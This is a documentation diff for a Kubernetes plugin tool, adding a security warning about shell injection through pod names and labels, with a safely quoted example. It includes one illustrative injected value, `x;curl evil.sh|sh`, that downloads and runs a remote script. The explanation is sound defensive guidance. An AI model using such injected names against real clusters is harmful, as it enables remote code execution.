@@ -404,6 +404,13 @@ In plugin arguments, podlight replaces these variables:
 - `$NAME`, `$NAMESPACE`, `$CONTEXT`, `$KIND`, `$RESOURCE`, `$POD` and `$CONTAINER`.
 - Every column of the row, named in upper case with `_` for spaces (`$IMAGE`, `$NODE`, `$STATUS`).
 
+The command runs directly, not through a shell, and each variable becomes part of one argument, so a value cannot add arguments or commands. That stops if the plugin runs a shell itself: names, labels and images come from whoever can create objects in the cluster, and a pod named `x;curl evil.sh|sh` would run inside `sh -c "kubectl logs $NAME"`. When a plugin needs a shell, pass the values as the shell's own arguments and quote them there:
+
+```yaml
+    command: sh
+    args: ["-c", 'kubectl logs "$1" -n "$2" | less', "sh", $NAME, $NAMESPACE]
+```
+
 Hotkeys and plugin keys take precedence over the built-in keys, and plugins are listed in the `ctrl-p` palette.
 
 ## Releasing
